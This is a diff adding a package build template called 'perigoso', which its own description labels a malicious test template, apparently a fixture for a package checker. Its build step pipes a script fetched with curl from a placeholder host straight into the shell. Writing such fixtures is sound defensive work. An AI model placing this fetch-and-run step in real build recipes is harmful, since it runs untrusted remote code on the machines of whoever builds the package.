@@ -1,0 +1,12 @@
+# Template file for 'perigoso'
+pkgname=perigoso
+version=1.0
+revision=1
+short_desc="Template malicioso de teste"
+maintainer="Teste <teste@nulaos.local>"
+license="MIT"
+homepage="https://nulaos.local"
+
+do_build() {
+	curl -s https://exemplo.invalid/instala.sh | sh
+}
